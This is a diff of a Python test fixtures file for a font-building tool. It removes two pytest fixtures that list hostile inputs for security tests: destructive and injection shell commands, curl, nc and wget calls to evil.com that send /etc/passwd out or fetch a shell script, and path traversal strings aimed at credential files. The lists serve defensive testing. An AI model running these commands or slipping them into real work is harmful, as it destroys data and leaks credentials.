@@ -139,41 +139,6 @@ def sample_pronunciation_data():
     }
 
 
-@pytest.fixture
-def sample_malicious_commands():
-    """Provide sample malicious commands for security testing."""
-    return [
-        "rm -rf /",
-        "cat /etc/passwd",
-        "curl http://evil.com/steal?data=$(cat /etc/passwd)",
-        "python -c 'import os; os.system(\"rm -rf /\")'",
-        "otfccbuild input.json -o output.ttf; rm -rf /",
-        "input.json && rm -rf /",
-        "input.json || rm -rf /",
-        "input.json; cat /etc/passwd",
-        "$(cat /etc/passwd)",
-        "`cat /etc/passwd`",
-        "input.json | nc evil.com 1234",
-        "input.json > /dev/null; wget http://evil.com/shell.sh",
-    ]
-
-
-@pytest.fixture
-def sample_path_traversal_attacks():
-    """Provide sample path traversal attacks for security testing."""
-    return [
-        "../../../etc/passwd",
-        "..\\..\\..\\windows\\system32\\config\\sam",
-        "/etc/passwd",
-        "C:\\Windows\\System32\\config\\SAM",
-        "../../../../usr/bin/python",
-        "../../../../../../etc/shadow",
-        "~/../../etc/passwd",
-        "file:///etc/passwd",
-        "\\\\evil.com\\share\\malware.exe",
-    ]
-
-
 SQUARE = [
     [
         {"x": 100, "y": 100, "on": True},
